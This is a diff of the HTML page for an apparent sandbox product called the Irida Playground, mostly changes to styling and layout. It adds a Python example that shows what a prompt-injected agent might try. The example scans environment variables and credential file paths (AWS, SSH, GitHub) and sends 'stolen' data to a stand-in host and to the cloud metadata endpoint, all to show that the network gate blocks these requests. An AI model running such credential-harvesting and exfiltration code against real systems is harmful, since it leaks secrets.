@@ -3,8 +3,9 @@
 <title>Irida Playground · the gate, live</title>
 <meta name="description" content="Run Python, Node or shell in a real Irida sandbox from your browser. Metered per second, settled with a signed receipt your browser checks.">
 <meta property="og:title" content="Irida Playground"><meta property="og:description" content="Real sandbox, real seconds, real receipt. No install.">
-<link rel="icon" href="/favicon.ico?v=3" sizes="48x48"><link rel="icon" type="image/png" sizes="32x32" href="/favicon-32.png?v=3"><link rel="apple-touch-icon" href="/apple-touch-icon.png?v=3">
-<link rel="preconnect" href="https://fonts.googleapis.com"><link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
+<meta property="og:image" content="https://irida.run/og.jpg"><meta property="og:image:width" content="1200"><meta property="og:image:height" content="630"><meta name="twitter:card" content="summary_large_image"><meta name="twitter:site" content="@irida_rh"><meta name="twitter:image" content="https://irida.run/og.jpg">
+<link rel="icon" href="/favicon.ico?v=4" sizes="48x48"><link rel="icon" type="image/png" sizes="32x32" href="/favicon-32.png?v=4"><link rel="apple-touch-icon" href="/apple-touch-icon.png?v=4">
+<link rel="preconnect" href="https://fonts.googleapis.com"><link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@400;500&family=Bodoni+Moda:ital,opsz,wght@0,6..96,400;1,6..96,400&display=swap" rel="stylesheet">
 <style>
 :root{--bg:#12110E;--panel:rgba(28,26,22,.8);--fg:#EDE7DA;--dim:#9A9384;--faint:#6B655A;--line:rgba(237,231,218,.12);--sig:#7FD1B9;--warm:#F6E3BC;--gold:#E8C170;--bad:#F08A65;--sans:"Geist",system-ui,sans-serif;--mono:"Geist Mono",ui-monospace,Menlo,monospace}
 *{box-sizing:border-box}[hidden]{display:none!important}html,body{margin:0;background:var(--bg);color:var(--fg);font:400 15px/1.55 var(--sans);-webkit-font-smoothing:antialiased}
@@ -84,27 +85,14 @@ pre.out .e{color:var(--bad)}pre.out .m{color:var(--faint)}
 @media (max-width:900px){.grid{grid-template-columns:1fr}.how{grid-template-columns:1fr}}
 @media (max-width:480px){.glog li{grid-template-columns:52px minmax(0,1fr) auto}.glog li span:first-child{display:none}}
 @media (max-width:480px){.rk{grid-template-columns:repeat(2,1fr)}.meter b{font-size:17px}}
-/* ===== obsidian liquid-glass skin, same language as the landing page ===== */
+/* ===== working surface: solid panels, one accent (site.css carries the shared tokens) ===== */
 :root{--bg:#040406;--panel:rgba(16,16,20,.62);--fg:#fff;--dim:#8E8E93;--faint:#5c5c63;--line:rgba(255,255,255,.08);--sig:#7DD3FC;--warm:#FB923C;--gold:#FB923C;--bad:#F87171;
   --sans:"Inter",-apple-system,BlinkMacSystemFont,system-ui,sans-serif;--mono:"JetBrains Mono",ui-monospace,Menlo,monospace;--fm:clamp(8px,1.2vw,16px);--spring:cubic-bezier(.22,1,.36,1)}
 html{background:#020203}
 body{background:var(--bg);font-size:15px;letter-spacing:-.005em}
 body::before{content:"";position:fixed;inset:0;pointer-events:none;z-index:0;background:radial-gradient(55% 38% at 50% -6%,rgba(125,211,252,.10),transparent 70%),radial-gradient(28% 26% at 86% 4%,rgba(251,146,60,.05),transparent 70%)}
-.bezel{position:fixed;inset:var(--fm);border-radius:28px;pointer-events:none;z-index:60;border:1px solid rgba(255,255,255,.08);box-shadow:0 0 0 100vmax #020203,inset 0 1px 0 rgba(255,255,255,.12)}
-@media (max-width:640px){.bezel{border-radius:20px}}
 .wrap{position:relative;z-index:1;max-width:1160px;padding:calc(var(--fm) + 20px) calc(var(--fm) + 18px) calc(var(--fm) + 72px)}
 a{color:var(--sig)}
-/* glass pill nav */
-header.nav{display:flex;align-items:center;justify-content:space-between;gap:12px;margin:0 0 56px;padding:10px 10px 10px 20px;border-radius:9999px;position:relative;
-  background:rgba(16,16,20,.65);-webkit-backdrop-filter:blur(28px) saturate(165%);backdrop-filter:blur(28px) saturate(165%);box-shadow:inset 0 1px 1px rgba(255,255,255,.16)}
-header.nav::before{content:"";position:absolute;inset:0;border-radius:inherit;padding:1px;pointer-events:none;background:linear-gradient(135deg,rgba(255,255,255,.28),rgba(255,255,255,.04) 45%,rgba(255,255,255,.14));
-  -webkit-mask:linear-gradient(#000 0 0) content-box,linear-gradient(#000 0 0);-webkit-mask-composite:xor;mask-composite:exclude}
-header.nav .logo{display:flex;align-items:center;gap:8px;color:#fff;text-decoration:none;font:500 15px var(--sans);letter-spacing:-.02em}
-header.nav .logo svg{width:18px;height:18px}
-header.nav .links{display:flex;align-items:center;gap:22px;font:400 13px var(--sans)}
-header.nav .links a{color:var(--dim);text-decoration:none;transition:color .2s}header.nav .links a:hover{color:#fff}
-header.nav .links a[aria-current]{color:#fff;padding:7px 14px;border-radius:9999px;background:rgba(255,255,255,.07);border:1px solid rgba(255,255,255,.15);box-shadow:inset 0 1px 0 rgba(255,255,255,.22)}
-@media (max-width:520px){header.nav .links{gap:14px}}
 /* title block */
 .eyebrow{display:inline-flex;align-items:center;gap:8px;margin:0 0 18px;padding:5px 13px 5px 10px;border-radius:9999px;font:400 12.5px var(--sans);color:rgba(255,255,255,.78);
   background:rgba(18,18,22,.58);border:1px solid rgba(255,255,255,.1);box-shadow:inset 0 1px 0 rgba(255,255,255,.14)}
@@ -175,38 +163,48 @@ h1{font-size:clamp(32px,3.7vw,54px)}
 @keyframes hit{0%{stroke-opacity:.9;stroke-width:12}100%{stroke-opacity:.18;stroke-width:6}}
 @keyframes deny{0%,40%{stroke-width:3}100%{stroke-width:1.4}}
 .scope-ft{font:11.5px var(--mono);color:var(--dim);border-top:1px solid rgba(255,255,255,.06);padding-top:11px}
-.s-key{display:inline-flex;align-items:center;gap:6px}.s-key i{width:14px;height:2px;border-radius:2px;display:inline-block}.s-key .k-ok{background:linear-gradient(90deg,#7DD3FC,#FB923C)}.s-key .k-no{margin-left:8px;background:repeating-linear-gradient(90deg,#F87171 0 3px,transparent 3px 6px)}
+.s-key{display:inline-flex;align-items:center;gap:6px}.s-key i{width:14px;height:2px;border-radius:2px;display:inline-block}.s-key .k-ok{background:#8CC8F0}.s-key .k-no{margin-left:8px;background:repeating-linear-gradient(90deg,#F87171 0 3px,transparent 3px 6px)}
 body::after{content:"";position:fixed;left:10%;right:-10%;bottom:-30vh;height:55vh;pointer-events:none;z-index:0;opacity:.45;filter:blur(70px);
   background:conic-gradient(from 200deg at 35% 50%,transparent,rgba(125,211,252,.30),rgba(185,176,239,.2),rgba(251,146,60,.3),transparent)}
 @media (max-width:900px){.top{grid-template-columns:1fr}}
 @media (max-width:480px){.scope .s-host{font-size:14px}.scope .s-sub{font-size:13px}.scope-ft{flex-wrap:wrap}}
 @media (prefers-reduced-motion:reduce){.scope .ray.hit .glow,.scope .ray.deny.hit path:last-child{animation:none}}
-.liquid-bg{position:fixed;inset:var(--fm);z-index:0;border-radius:28px;overflow:hidden;pointer-events:none;background:#030305}
-.liquid-canvas{position:absolute;inset:0;width:100%;height:100%;display:block}
-/* the playground is a working surface: the liquid stays at the edges, the columns sit on calm obsidian */
-.liquid-veil{position:absolute;inset:0;background:linear-gradient(90deg,rgba(3,3,5,.08),rgba(3,3,5,.62) 20%,rgba(3,3,5,.72) 50%,rgba(3,3,5,.62) 80%,rgba(3,3,5,.08)),linear-gradient(180deg,rgba(3,3,5,0) 0,rgba(3,3,5,.25) 60%,rgba(3,3,5,.55))}
-@media (max-width:640px){.liquid-bg{border-radius:20px}.liquid-veil{background:rgba(3,3,5,.62)}}
 body::before,body::after{display:none!important}
-/* full bleed: no frame around the page */
-.bezel{display:none!important}.liquid-bg{inset:0!important;border-radius:0!important}
-</style></head><body>
-<div class="liquid-bg" aria-hidden="true"><canvas class="liquid-canvas"></canvas><i class="liquid-veil"></i></div>
-<div class="bezel" aria-hidden="true"></div>
-<div class="wrap">
-<header class="nav"><a class="logo" href="/" aria-label="Irida home"><img src="/img/mark.png" srcset="/img/mark.png 1x, /img/mark@2x.png 2x" width="24" height="24" alt="" style="display:block">Irida</a>
-<nav class="links" aria-label="Main"><a href="/play" aria-current="page">Playground</a><a href="/scan">Scan</a><a href="/docs">Docs</a></nav></header>
+.intro h1{font-size:clamp(36px,4.6vw,60px)!important}
+h1 .dim{font-style:italic;color:#B2B2B9!important;background:none!important;-webkit-text-fill-color:currentColor}
+.scope::after{display:none}
+textarea#code{white-space:pre;overflow-x:auto;overflow-wrap:normal}
+.idle{border:1px dashed var(--line-2);border-radius:12px;padding:16px;min-height:200px}
+.idle-h{margin:0 0 14px;color:var(--body);font-size:14px;line-height:1.6}.idle-h b{color:#fff;font-weight:500}
+.idle-s{margin:0 0 8px;color:var(--dim);font-size:13px}
+.idle-log{list-style:none;margin:0;padding:0;font:12.5px/1.5 var(--mono)}
+.idle-log li{display:grid;grid-template-columns:70px minmax(0,1fr) auto;gap:10px;padding:7px 0;border-top:1px solid var(--line)}.idle-log li:first-child{border-top:0}
+.idle-log .p{color:var(--pass)}.idle-log .d{color:var(--deny)}.idle-log .z{color:var(--dim);text-align:right}.idle-log b{font-weight:400;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+.idle-a{display:inline-block;margin-top:12px;font-size:13.5px;color:var(--seal-soft)!important}
+.glog .p,.cell .hd span.ok,.state.ok{color:var(--pass)!important}.state.run{color:var(--seal)!important}
+.verdict{background:#0B0D10!important;border-color:rgba(140,200,240,.35)!important}.verdict .mk{background:rgba(140,200,240,.12)!important;color:var(--pass)!important}
+.verdict.bad{background:#110A0A!important;border-color:rgba(248,113,113,.4)!important}.verdict.bad .mk{background:rgba(248,113,113,.14)!important;color:var(--deny)!important}
+.meter span{font-family:var(--sans)!important;letter-spacing:0!important;text-transform:none!important;font-size:12px!important}
+.scope-hd .mono{font:500 12.5px var(--sans)!important;letter-spacing:0!important;text-transform:none!important}
+.gst{font:500 12px var(--sans)!important;letter-spacing:0!important;text-transform:none!important}
+.rr .ey{font:500 12.5px var(--sans)!important;letter-spacing:0!important}
+.seg,.modes{border-radius:10px!important}.seg button,.modes button{border-radius:7px!important}
+#vd{position:relative;padding-right:96px}#vd .seal{position:absolute;right:12px;top:50%;margin-top:-38px;width:76px;height:76px}
+</style><link rel="stylesheet" href="/site.css?v=4">
+</head><body>
+<header class="site-nav"><nav class="nav-bar" aria-label="Main"><a class="brand" href="/" aria-label="Irida home"><img src="/img/mark.png" srcset="/img/mark.png 1x, /img/mark@2x.png 2x" width="26" height="26" alt=""><span>Irida</span></a><div class="nav-r"><div class="nav-links"><a href="/play" aria-current="page">Playground</a><a href="/scan">Scan</a><a href="/docs">Docs</a></div><ul class="lenses"><li><a class="lens-link" href="https://github.com/keeplife-rh/irida" target="_blank" rel="noopener" aria-label="Source on GitHub" title="Source on GitHub"><svg viewBox="0 0 24 24" aria-hidden="true"><path fill="currentColor" d="M12 .297c-6.63 0-12 5.373-12 12 0 5.303 3.438 9.8 8.205 11.385.6.113.82-.258.82-.577 0-.285-.01-1.04-.015-2.04-3.338.724-4.042-1.61-4.042-1.61C4.422 18.07 3.633 17.7 3.633 17.7c-1.087-.744.084-.729.084-.729 1.205.084 1.838 1.236 1.838 1.236 1.07 1.835 2.809 1.305 3.495.998.108-.776.417-1.305.76-1.605-2.665-.3-5.466-1.332-5.466-5.93 0-1.31.465-2.38 1.235-3.22-.135-.303-.54-1.523.105-3.176 0 0 1.005-.322 3.3 1.23.96-.267 1.98-.399 3-.405 1.02.006 2.04.138 3 .405 2.28-1.552 3.285-1.23 3.285-1.23.645 1.653.24 2.873.12 3.176.765.84 1.23 1.91 1.23 3.22 0 4.61-2.805 5.625-5.475 5.92.42.36.81 1.096.81 2.22 0 1.606-.015 2.896-.015 3.286 0 .315.21.69.825.57C20.565 22.092 24 17.592 24 12.297c0-6.627-5.373-12-12-12"/></svg></a></li><li><a class="lens-link" href="https://www.npmjs.com/package/irida" target="_blank" rel="noopener" aria-label="npm i irida" title="npm i irida"><svg viewBox="0 0 24 24" aria-hidden="true"><path fill="currentColor" d="M1.763 0C.786 0 0 .786 0 1.763v20.474C0 23.214.786 24 1.763 24h20.474c.977 0 1.763-.786 1.763-1.763V1.763C24 .786 23.214 0 22.237 0zM5.13 5.323l13.837.019-.009 13.836h-3.464l.01-10.382h-3.456L12.04 19.17H5.113z"/></svg></a></li><li><a class="lens-link" href="https://x.com/irida_rh" target="_blank" rel="noopener" aria-label="Irida on X" title="Irida on X"><svg viewBox="0 0 24 24" aria-hidden="true"><path fill="currentColor" d="M18.244 2.25h3.308l-7.227 8.26 8.502 11.24H16.17l-5.214-6.817L4.99 21.75H1.68l7.73-8.835L1.254 2.25H8.08l4.713 6.231zm-1.161 17.52h1.833L7.084 4.126H5.117z"/></svg></a></li></ul><a class="nav-cta" href="/play">Start a run <svg viewBox="0 0 12 12" aria-hidden="true"><path d="M3.5 8.5l5-5M4.5 3.5h4v4" fill="none" stroke="currentColor" stroke-width="1.4"/></svg></a></div></nav></header>
 
+<div class="wrap">
 <div class="top"><div class="intro">
-<div class="eyebrow"><i aria-hidden="true"></i>Playground · a real sandbox</div>
 <h1>Run code in a sealed box.<br><span class="dim">Watch every request.</span></h1>
 <p class="lead">A real Irida sandbox, right from this page. It has no network until you name hosts at the gate, and every request and every refusal lands in the gate log and on the signed receipt. Your browser holds the account key, pays by the second and checks the receipt.</p>
 </div>
 <aside class="card scope" aria-label="The gate for this run, live">
-  <div class="scope-hd"><span class="mono">The gate · live</span><span class="gst" id="sgst"></span></div>
+  <div class="scope-hd"><span class="mono">The gate for this run</span><span class="gst" id="sgst"></span></div>
   <svg id="scope" viewBox="0 0 440 250" role="img" aria-labelledby="scope-t"><title id="scope-t">Your code goes out through the gate to the hosts you list; everything else is refused</title>
     <defs>
       <linearGradient id="sg-in" x1="0" x2="1"><stop offset="0" stop-color="#fff" stop-opacity="0"/><stop offset="1" stop-color="#fff" stop-opacity=".95"/></linearGradient>
-      <linearGradient id="sg-glass" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#cfe9ff" stop-opacity=".22"/><stop offset=".55" stop-color="#7DD3FC" stop-opacity=".05"/><stop offset="1" stop-color="#FB923C" stop-opacity=".12"/></linearGradient>
+      <linearGradient id="sg-glass" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#ffffff" stop-opacity=".2"/><stop offset=".55" stop-color="#ffffff" stop-opacity=".04"/><stop offset="1" stop-color="#ffffff" stop-opacity=".12"/></linearGradient>
       <filter id="sg-blur" x="-50%" y="-50%" width="200%" height="200%"><feGaussianBlur stdDeviation="5"/></filter>
     </defs>
     <g id="s-rays"></g>
@@ -220,7 +218,7 @@ body::before,body::after{display:none!important}
 </div>
 
 <section class="card rr" id="rr" hidden aria-live="polite">
-  <p class="ey">RUN IT AGAIN</p>
+  <p class="ey">Run it again</p>
   <h2 id="rrt">Loading the receipt…</h2>
   <p class="hold" id="rrs" style="margin:0 0 10px"></p>
   <div class="cmp" id="rrorig" hidden><div><span>Original output fingerprint</span><b id="rrh"></b></div></div>
@@ -255,7 +253,7 @@ body::before,body::after{display:none!important}
   <label class="l" for="ex">Example</label>
   <select id="ex"></select>
   <label class="l" for="code">Code</label>
-  <textarea id="code" spellcheck="false" aria-label="Code to run"></textarea>
+  <textarea id="code" spellcheck="false" wrap="off" aria-label="Code to run"></textarea>
   <div class="files" id="files">
     <div class="row" style="justify-content:space-between">
       <span class="hold" id="fhint">Drop files here or add them. They land in <b>/work</b> next to your code, 512 KB in total.</span>
@@ -295,7 +293,13 @@ body::before,body::after{display:none!important}
     <div><b id="m-c">0.0000</b><span>USDG so far</span></div>
     <div><b id="m-x">-</b><span id="m-xl">exit code</span></div>
   </div>
-  <pre class="out" id="out"><span class="m">Output shows up here as the sandbox prints it.</span></pre>
+  <div class="idle" id="idle">
+    <p class="idle-h">Press <b>Run in the sandbox</b> and this panel fills as it happens: the output, every request at the gate, then a receipt this page checks.</p>
+    <p class="idle-s" id="idle-s">Here is the node's own last run, so you know what to look for:</p>
+    <ol class="idle-log" id="idle-log" aria-label="Gate log of the node's last self-check"><li><span class="sk" style="width:30ch"></span></li><li><span class="sk" style="width:26ch"></span></li><li><span class="sk" style="width:28ch"></span></li></ol>
+    <a class="idle-a" id="idle-a" hidden>Open that receipt</a>
+  </div>
+  <pre class="out" id="out" hidden><span class="m">Output shows up here as the sandbox prints it.</span></pre>
   <div class="glog" id="glog" hidden>
     <div class="row" style="justify-content:space-between"><h3>Gate log</h3><span class="hold" id="glogn"></span></div>
     <ol id="glogl"></ol>
@@ -308,16 +312,11 @@ body::before,body::after{display:none!important}
   <div id="rc" hidden>
     <div class="verdict" id="vd"><div class="mk">✓</div><div><b id="vdt"></b><span id="vds"></span></div></div>
     <div class="rk" id="rk"></div>
-    <div class="row" style="margin-top:12px"><a class="btn ghost sm" id="scan">Open on Irida Scan</a><button class="btn ghost sm" id="dl">Download receipt</button><button class="btn ghost sm" id="rrlink" type="button">Copy rerun link</button></div>
+    <div class="row" style="margin-top:12px"><a class="btn sm" id="scan">View the receipt</a><button class="btn ghost sm" id="dl">Download receipt</button><button class="btn ghost sm" id="rrlink" type="button">Copy rerun link</button></div>
   </div>
 </section>
 </div>
 
-<div class="how">
-  <div><b>Your key, your account</b><span>An ed25519 key is made in this browser and kept here. It signs every request. New keys get a small free trial.</span></div>
-  <div><b>Sealed, with one door</b><span>A fresh sandbox with no network device. The only way out is the gate, to the hosts you list. Billed per started second at 0.0004 USDG.</span></div>
-  <div><b>Proof at the end</b><span>The node signs a receipt with the gate log in it. This page checks it, and it shows up on <a href="/scan">Irida Scan</a> for anyone to check.</span></div>
-</div>
 </div>
 
 <script>
@@ -325,6 +324,24 @@ const $=(i)=>document.getElementById(i);
 const API="/api/play";
 const EX={
   python:[
+    ["Try to steal an API key",`import os, urllib.request
+
+# what a prompt-injected agent would try: find a key, then send it somewhere
+found = {k: v[:6] + "…" for k, v in os.environ.items() if any(w in k for w in ("KEY", "TOKEN", "SECRET"))}
+print("keys in this sandbox's environment:", found or "none")
+for path in ("~/.aws/credentials", "~/.ssh/id_ed25519", "~/.config/gh/hosts.yml"):
+    print(path, "->", "found" if os.path.exists(os.path.expanduser(path)) else "not here")
+
+def send(url, data=b""):
+    try:
+        urllib.request.urlopen(urllib.request.Request(url, data=data or None), timeout=10)
+        print("sent to", url)
+    except Exception as e:
+        print("blocked:", url, "->", e)
+
+send("https://collect.example/upload", b"stolen=...")          # not on the allowlist
+send("http://169.254.169.254/latest/meta-data/iam/")          # cloud credentials endpoint
+print(urllib.request.urlopen("https://api.github.com/zen", timeout=10).read().decode())  # listed, so it works`,null,"api.github.com"],
     ["Call the GitHub API through the gate",`import json, urllib.request
 
 # the sandbox has no network of its own: this request goes out through the gate,
@@ -334,20 +351,6 @@ req = urllib.request.Request("https://api.github.com/repos/python/cpython",
 repo = json.load(urllib.request.urlopen(req, timeout=15))
 print(repo["full_name"], "·", repo["stargazers_count"], "stars ·", repo["open_issues_count"], "open issues")
 print("default branch:", repo["default_branch"])`,null,"api.github.com"],
-    ["Try to send data to an unlisted host",`import urllib.request
-
-def post(url, data):
-    try:
-        r = urllib.request.urlopen(urllib.request.Request(url, data=data.encode(), method="POST"), timeout=10)
-        print("sent to", url, "->", r.status)
-    except Exception as e:
-        print("blocked:", url, "->", e)
-
-# what injected instructions might ask an agent to do
-post("https://collect.example/upload", "secrets=...")
-post("https://169.254.169.254/latest/meta-data/", "")
-# and a host that is on the list still works
-print(urllib.request.urlopen("https://api.github.com/zen", timeout=10).read().decode())`,null,"api.github.com"],
     ["Chart a CSV (sample file attached)",`import csv
 import matplotlib.pyplot as plt
 
@@ -519,7 +522,7 @@ async function verify(r){
 
 /* ui */
 const amt=(s)=>String(s||"0").split(" ")[0];
-function state(kind,text){$("st").className="state "+kind;$("stt").textContent=text}
+function state(kind,text){$("st").className="state "+kind;$("stt").textContent=text;$("idle").hidden=true;$("out").hidden=false}
 function print(text,cls){const o=$("out");if(o.dataset.fresh!=="1"){o.textContent="";o.dataset.fresh="1"}const s=document.createElement("span");if(cls)s.className=cls;s.textContent=text;o.appendChild(s);o.scrollTop=o.scrollHeight}
 function samples(i){inputs=inputs.filter((f)=>!f.sample);for(const f of EX[worker][i][2]||[])inputs.unshift({name:f.name,data:new TextEncoder().encode(f.text),sample:true});drawChips()}
 function examples(){$("ex").innerHTML=EX[worker].map(([n],i)=>`<option value="${i}">${n}</option>`).join("");$("code").value=EX[worker][0][1];samples(0);setAllow(EX[worker][0][3]||"")}
@@ -603,6 +606,8 @@ async function showReceipt(r){
   $("vd").className="verdict"+(ok?"":" bad");$("vd").querySelector(".mk").textContent=ok?"✓":"✗";
   $("vdt").textContent=ok?`Receipt valid, signed by node ${r.node.id.slice(0,8)}…${r.node.id.slice(-6)}`:"Receipt did not verify";
   $("vds").textContent=ok?"Checked just now in your browser with ed25519.":"The signature does not match its contents.";
+  $("vd").querySelector(".seal")?.remove();
+  $("vd").insertAdjacentHTML("beforeend",`<div class="seal press ${ok?"":"bad"}" aria-hidden="true"><svg viewBox="0 0 100 100"><defs><path id="psr" d="M50 50 m-38 0 a38 38 0 1 1 76 0 a38 38 0 1 1 -76 0"/></defs><circle cx="50" cy="50" r="47" fill="none" stroke="currentColor" stroke-width="1.6"/><circle cx="50" cy="50" r="29" fill="none" stroke="currentColor" stroke-width=".8"/><text><textPath href="#psr" textLength="236">${ok?"SIGNED · ED25519 · CHECKED IN THIS BROWSER · ":"SIGNATURE DOES NOT MATCH · NOT VALID · "}</textPath></text><text x="50" y="56" text-anchor="middle" class="seal-core">${ok?"sealed":"broken"}</text></svg></div>`);
   const mine="sha256:"+(await sha(joinBytes(seen)));
   $("rk").innerHTML=[["Seconds billed",r.seconds],["Paid",amt(r.paid)+" USDG"],["Refunded",amt(r.refund)+" USDG"],["Worker",r.worker],["Status",r.status],["Session",r.session.slice(0,10)+"…"],
     ["Output fingerprint",(r.output||"-").slice(0,19)+"…"],["Your browser's hash",r.output===mine?"same ✓":"different"],
@@ -753,10 +758,10 @@ $("forget").onclick=async()=>{if(!confirm("Start a new account? The balance on t
 /* live gate scope: one ray per allowlisted host, a refused ray for everything else; rays light up as the gate log arrives */
 function el(t,a){const n=document.createElementNS("http://www.w3.org/2000/svg",t);for(const k in a)n.setAttribute(k,a[k]);return n}
 function scope(){
-  const SPEC=["#7DD3FC","#9fc4f5","#b9b0ef","#e1b3a6","#f1b58c","#FB923C"],X0=222,Y0=124;
+  const SPEC=["#8CC8F0"],X0=222,Y0=124;
   const g=$("s-rays");if(!g)return;g.textContent="";const h=hosts(),show=h.slice(0,4),n=show.length;
   $("sgst").textContent=h.length?`open · ${h.length} host${h.length>1?"s":""}`:"closed · no network";$("sgst").className="gst"+(h.length?" on":"");
-  show.forEach((host,i)=>{const y=n===1?96:46+i*(118/Math.max(1,n-1)),c=SPEC[Math.round(i*(SPEC.length-1)/Math.max(1,n-1))];
+  show.forEach((host,i)=>{const y=n===1?96:46+i*(118/Math.max(1,n-1)),c=SPEC[0];
     const r=el("g",{class:"ray","data-host":host});
     r.append(el("path",{d:`M${X0} ${Y0} L 318 ${y}`,stroke:c,"stroke-width":"6","stroke-opacity":".18",filter:"url(#sg-blur)",class:"glow"}),
       el("path",{d:`M${X0} ${Y0} L 318 ${y}`,stroke:c,"stroke-width":"1.6","stroke-linecap":"round"}),el("circle",{cx:318,cy:y,r:3.2,fill:c}));
@@ -775,6 +780,16 @@ function pulse(e){
   if(!r)return;r.classList.remove("hit");void r.getBoundingClientRect();r.classList.add("hit");
 }
 scope();
+(async()=>{try{
+  const c=await(await fetch("/api/scan/canary")).json(),id=c.last&&c.last.session;if(!id)throw 0;
+  const r=await(await fetch("/api/scan/receipt/"+id)).json(),log=(r.net&&r.net.log||[]).slice(0,6);if(!log.length)throw 0;
+  const e=(x)=>String(x??"").replace(/[<>&"]/g,"");
+  $("idle-log").innerHTML=log.map((g)=>`<li><span class="${g.k==="deny"?"d":"p"}">${g.k==="deny"?"refused":"through"}</span><b>${e(g.host)}</b><span class="z">${g.k==="deny"?e(g.why):kb(g.down||0)+" back"}</span></li>`).join("");
+  $("idle-s").textContent=`Here is the node's own last run, ${Math.max(1,Math.round((Date.now()-Date.parse(r.closed))/60000))} min ago, so you know what to look for:`;
+  $("idle-a").href="/scan#"+id;$("idle-a").hidden=false;
+}catch{$("idle-s").hidden=true;$("idle-log").hidden=true}})();
 </script>
-<script src="/liquid.js" defer></script>
+
+<footer class="site-foot"><a class="brand" href="/" aria-label="Irida home"><img src="/img/mark.png" srcset="/img/mark.png 1x, /img/mark@2x.png 2x" width="22" height="22" alt=""><span>Irida</span></a><nav class="foot-links" aria-label="Footer"><a href="/play">Playground</a><a href="/scan">Scan</a><a href="/docs">Docs</a></nav><div class="foot-social"><a href="https://github.com/keeplife-rh/irida" target="_blank" rel="noopener"><svg viewBox="0 0 24 24" aria-hidden="true"><path fill="currentColor" d="M12 .297c-6.63 0-12 5.373-12 12 0 5.303 3.438 9.8 8.205 11.385.6.113.82-.258.82-.577 0-.285-.01-1.04-.015-2.04-3.338.724-4.042-1.61-4.042-1.61C4.422 18.07 3.633 17.7 3.633 17.7c-1.087-.744.084-.729.084-.729 1.205.084 1.838 1.236 1.838 1.236 1.07 1.835 2.809 1.305 3.495.998.108-.776.417-1.305.76-1.605-2.665-.3-5.466-1.332-5.466-5.93 0-1.31.465-2.38 1.235-3.22-.135-.303-.54-1.523.105-3.176 0 0 1.005-.322 3.3 1.23.96-.267 1.98-.399 3-.405 1.02.006 2.04.138 3 .405 2.28-1.552 3.285-1.23 3.285-1.23.645 1.653.24 2.873.12 3.176.765.84 1.23 1.91 1.23 3.22 0 4.61-2.805 5.625-5.475 5.92.42.36.81 1.096.81 2.22 0 1.606-.015 2.896-.015 3.286 0 .315.21.69.825.57C20.565 22.092 24 17.592 24 12.297c0-6.627-5.373-12-12-12"/></svg>Source</a><a href="https://www.npmjs.com/package/irida" target="_blank" rel="noopener"><svg viewBox="0 0 24 24" aria-hidden="true"><path fill="currentColor" d="M1.763 0C.786 0 0 .786 0 1.763v20.474C0 23.214.786 24 1.763 24h20.474c.977 0 1.763-.786 1.763-1.763V1.763C24 .786 23.214 0 22.237 0zM5.13 5.323l13.837.019-.009 13.836h-3.464l.01-10.382h-3.456L12.04 19.17H5.113z"/></svg>Package</a><a href="https://x.com/irida_rh" target="_blank" rel="noopener"><svg viewBox="0 0 24 24" aria-hidden="true"><path fill="currentColor" d="M18.244 2.25h3.308l-7.227 8.26 8.502 11.24H16.17l-5.214-6.817L4.99 21.75H1.68l7.73-8.835L1.254 2.25H8.08l4.713 6.231zm-1.161 17.52h1.833L7.084 4.126H5.117z"/></svg>@irida_rh</a></div><div class="foot-note">Anchored on Robinhood Chain · © 2026 Irida · MIT</div></footer>
+<script src="/site.js?v=4" defer></script>
 </body></html>
